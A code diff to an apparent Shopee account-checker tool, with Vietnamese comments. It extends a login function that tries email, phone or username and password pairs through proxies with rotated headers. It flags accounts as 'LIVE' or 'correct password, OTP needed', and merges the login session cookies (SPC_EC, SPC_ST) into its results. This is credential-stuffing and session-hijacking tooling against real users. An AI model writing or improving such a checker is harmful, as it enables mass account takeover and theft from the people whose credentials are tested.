@@ -1,3 +1,4 @@
+import re
 import time
 from dataclasses import dataclass, field
 from typing import Dict, Optional, Any
@@ -204,8 +205,8 @@ def check_account_sync(
     hashed_pass = hash_shopee_password(password_plain)
     fingerprint = security_device_fingerprint or headers.get("af-ac-enc-sz-token", "")
 
-    payload = {
-        "email": email.strip(),
+    login_id = (email or username or "").strip()
+    payload: Dict[str, Any] = {
         "password": hashed_pass,
         "support_ivs": True,
         "stay_logged_in": True,
@@ -213,6 +214,12 @@ def check_account_sync(
             "security_device_fingerprint": fingerprint
         }
     }
+    if "@" in login_id:
+        payload["email"] = login_id
+    elif re.match(r"^(?:\+?84|0)\d{8,11}$", login_id):
+        payload["phone"] = login_id.lstrip("+")
+    else:
+        payload["username"] = login_id
 
     proxies = {"http": proxy, "https": proxy} if proxy else None
     start_time = time.time()
@@ -243,6 +250,19 @@ def check_account_sync(
                 used_proxy=proxy
             )
 
+        if resp.status_code != 200:
+            logger.warning(f"[{email}] HTTP {resp.status_code} từ Shopee ({elapsed_ms}ms)")
+            return CheckResult(
+                email=email,
+                username=username,
+                status=AccountStatus.FAILED,
+                error_code=resp.status_code,
+                error_msg=f"HTTP {resp.status_code}",
+                elapsed_ms=elapsed_ms,
+                used_header_idx=header_idx,
+                used_proxy=proxy
+            )
+
         data = resp.json()
         error_code = data.get("error", -1)
         error_msg = data.get("error_msg", "")
@@ -250,8 +270,8 @@ def check_account_sync(
 
         # Map Error Code
         if error_code == 0:
-            # Login thành công hoàn toàn
-            captured_cookies = dict(resp.cookies)
+            # Login thành công hoàn toàn: hợp nhất cookies request (SPC_F, csrftoken) và cookies response (SPC_EC, SPC_ST...)
+            captured_cookies = {**(cookies or {}), **dict(resp.cookies)}
             logger.info(f"[{email}] 🟢 LIVE (Thành công hoàn toàn) ({elapsed_ms}ms)")
             return CheckResult(
                 email=email,
@@ -266,18 +286,18 @@ def check_account_sync(
                 used_proxy=proxy
             )
 
-        elif error_code == 98:
-            # IVS Email Verification (Đúng pass)
+        elif error_code in (98, 25):
+            # IVS Email / OTP Verification (Đúng pass)
             ivs_flow_no = res_data.get("ivs_flow_no") if res_data else None
             ivs_token = res_data.get("ivs_token") if res_data else None
-            captured_cookies = dict(resp.cookies)
-            logger.info(f"[{email}] 🟡 LIVE / IVS_VERIFY (Đúng Pass - Cần xác minh Email) ({elapsed_ms}ms)")
+            captured_cookies = {**(cookies or {}), **dict(resp.cookies)}
+            logger.info(f"[{email}] 🟡 LIVE / IVS_VERIFY (Đúng Pass - Cần xác minh OTP/Email, code={error_code}) ({elapsed_ms}ms)")
             return CheckResult(
                 email=email,
                 username=username,
                 status=AccountStatus.IVS_VERIFY,
                 error_code=98,
-                error_msg="IVS Verification Required",
+                error_msg=error_msg or "IVS Verification Required",
                 ivs_flow_no=ivs_flow_no,
                 ivs_token=ivs_token,
                 cookies=captured_cookies,
@@ -365,10 +385,12 @@ def check_account_sync(
     except Exception as e:
         elapsed_ms = int((time.time() - start_time) * 1000)
         logger.error(f"[{email}] 💥 Exception khi gọi Shopee API: {e}")
+        err_lower = str(e).lower()
+        is_timeout = "timed out" in err_lower or "timeout" in err_lower
         return CheckResult(
             email=email,
             username=username,
-            status=AccountStatus.TIMEOUT if "timeout" in str(e).lower() else AccountStatus.FAILED,
+            status=AccountStatus.TIMEOUT if is_timeout else AccountStatus.FAILED,
             error_code=-1,
             error_msg=str(e),
             elapsed_ms=elapsed_ms,
